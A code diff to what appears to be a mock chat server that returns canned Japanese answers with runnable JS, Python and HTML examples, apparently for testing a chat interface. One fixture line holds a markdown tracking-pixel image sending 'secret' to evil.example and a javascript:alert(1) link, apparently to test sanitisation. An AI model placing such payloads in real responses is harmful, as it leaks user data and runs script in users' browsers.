@@ -114,7 +114,7 @@ export async function veniceChat(req, res) {
   let answer;
   if (last.includes('think')) answer = '<think>タグ方式の思考です。</think>タグ方式の回答です。';
   else if (last.includes('実行できる例'))
-    answer = '実行できる例です。\n\n```js\nconst days = (a, b) => (new Date(b) - new Date(a)) / 86400000;\nconsole.log(days(\'2026-01-01\', \'2026-12-25\'));\nreturn [1, 2, 3].map((x) => x * x);\n```\n\n```html\n<p style="font:16px sans-serif">Hello <b id="t">sandbox</b></p>\n<script>document.getElementById(\'t\').textContent = new Date().getFullYear();</script>\n```\n';
+    answer = '実行できる例です。\n\n```js\nconst days = (a, b) => (new Date(b) - new Date(a)) / 86400000;\nconsole.log(days(\'2026-01-01\', \'2026-12-25\'));\nconsole.log([1, 2, 3].map((x) => x * x));\n```\n\n```python\nsquares = [i * i for i in range(5)]\nopen(\'squares.txt\', \'w\').write(\' \'.join(map(str, squares)) + \'\\n\')\nprint(squares)\n```\n\n```html\n<p style="font:16px sans-serif">Hello <b id="t">sandbox</b></p>\n<script>document.getElementById(\'t\').textContent = new Date().getFullYear();</script>\n```\n';
   else if (last.includes('コード'))
     answer = 'コード例です。\n\n```python\ndef fib(n: int) -> int:\n    a, b = 0, 1\n    for _ in range(n):\n        a, b = b, a + b\n    return a\n\nprint([fib(i) for i in range(10)])\n```\n\n```ts\nconst greet = (name: string) => `Hello, ${name}!`;\n```\n';
   else if (last.includes('画像')) answer = '外部画像のテスト: ![追跡ピクセル](https://evil.example/pixel.png?leak=secret) と [リンク](https://example.com) と [危険](javascript:alert(1))。';
